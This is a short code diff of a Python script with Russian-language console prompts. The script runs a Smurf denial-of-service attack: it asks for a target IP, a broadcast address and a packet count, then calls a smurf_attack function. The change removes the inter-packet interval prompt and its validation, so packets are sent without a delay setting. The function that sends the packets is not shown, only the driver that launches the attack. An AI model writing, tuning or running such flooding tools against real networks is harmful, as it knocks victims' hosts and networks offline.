@@ -53,8 +53,6 @@ def main():
 
             bfr = f"Введите количество пакетов для отправки (по умолчанию {DEFAULT_SMURF_PACKET_COUNT})"
             count_str = Prompt.ask(bfr, default=str(DEFAULT_SMURF_PACKET_COUNT))
-            bfr = f"Введите интервал между пакетами в секундах (по умолчанию {DEFAULT_SMURF_PACKET_INTERVAL})"
-            interval_str = Prompt.ask(bfr, default=str(DEFAULT_SMURF_PACKET_INTERVAL))
 
             try:
                 count = int(count_str)
@@ -64,18 +62,10 @@ def main():
                 console.print(f"[red]Некорректное число пакетов. Используется значение по умолчанию: {DEFAULT_SMURF_PACKET_COUNT}[/red]")
                 count = DEFAULT_SMURF_PACKET_COUNT
 
-            try:
-                interval = float(interval_str)
-                if interval < 0:
-                    raise ValueError()
-            except ValueError:
-                console.print(f"[red]Некорректный интервал. Используется значение по умолчанию: {DEFAULT_SMURF_PACKET_INTERVAL}[/red]")
-                interval = DEFAULT_SMURF_PACKET_INTERVAL
-
-            bfr = f"[yellow]Запуск Smurf-атаки на {target_ip} через broadcast {broadcast_ip} — {count} пакетов с интервалом {interval} секунд[/yellow]"
+            bfr = f"[yellow]Запуск Smurf-атаки на {target_ip} через broadcast {broadcast_ip} — {count} пакетов"
             console.print(bfr)
 
-            smurf_attack(target_ip, broadcast_ip, count, interval)
+            smurf_attack(target_ip, broadcast_ip, count)
 
 
 if __name__ == "__main__":
